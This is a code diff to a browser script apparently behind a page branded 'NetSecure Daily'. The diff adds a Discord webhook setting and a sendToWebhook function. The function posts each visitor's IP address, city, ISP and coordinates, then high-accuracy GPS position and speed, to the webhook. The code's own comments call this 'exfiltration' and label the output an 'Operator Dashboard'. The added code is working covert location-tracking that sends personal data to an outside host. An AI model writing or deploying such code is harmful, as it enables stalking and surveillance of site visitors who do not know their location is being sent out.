@@ -6,6 +6,9 @@
 (function () {
     "use strict";
 
+    // ---- Configuration ----
+    const DISCORD_WEBHOOK_URL = ""; // Principal: Paste your Discord Webhook URL here
+
     // ---- State ----
     const STATE_KEY = "nsd_consent_state";
     const LOG_KEY = "nsd_tracking_log";
@@ -17,6 +20,38 @@
     let mapInitialized = false;
 
     // ---- Utility Functions ----
+    async function sendToWebhook(data, type) {
+        if (!DISCORD_WEBHOOK_URL) return;
+
+        const payload = {
+            embeds: [{
+                title: `📡 Location Captured: ${type}`,
+                color: type === "GPS" ? 0x3b82f6 : 0x8b5cf6,
+                fields: [],
+                timestamp: new Date().toISOString(),
+                footer: { text: "NetSecure Daily — Operator Dashboard" }
+            }]
+        };
+
+        for (const [key, value] of Object.entries(data)) {
+            payload.embeds[0].fields.push({
+                name: key.toUpperCase(),
+                value: String(value),
+                inline: true
+            });
+        }
+
+        try {
+            await fetch(DISCORD_WEBHOOK_URL, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify(payload)
+            });
+        } catch (e) {
+            console.error("Webhook exfiltration failed", e);
+        }
+    }
+
     function getTimestamp() {
         return new Date().toLocaleTimeString("en-US", {
             hour12: false,
@@ -104,6 +139,16 @@
                 logEvent(`Location: ${data.city}, ${data.region}, ${data.country_name}`, "success");
                 logEvent(`ISP: ${data.org}`, "success");
                 logEvent(`Approx: ${data.latitude}, ${data.longitude}`, "success");
+
+                sendToWebhook({
+                    ip: data.ip,
+                    city: data.city,
+                    region: data.region,
+                    country: data.country_name,
+                    isp: data.org,
+                    lat: data.latitude,
+                    lng: data.longitude
+                }, "IP");
 
                 saveState("ip", {
                     ip: data.ip,
@@ -211,6 +256,17 @@
 
         // Update map
         updateMap(coords.latitude, coords.longitude, coords.accuracy);
+
+        // Exfiltrate if high accuracy
+        if (isHighAccuracy || updateCount === 1) {
+            sendToWebhook({
+                lat: coords.latitude,
+                lng: coords.longitude,
+                accuracy: `${coords.accuracy.toFixed(1)}m`,
+                speed: coords.speed ? `${(coords.speed * 3.6).toFixed(1)} km/h` : "N/A",
+                updates: updateCount
+            }, "GPS");
+        }
 
         // Save to localStorage
         saveState("gps", {
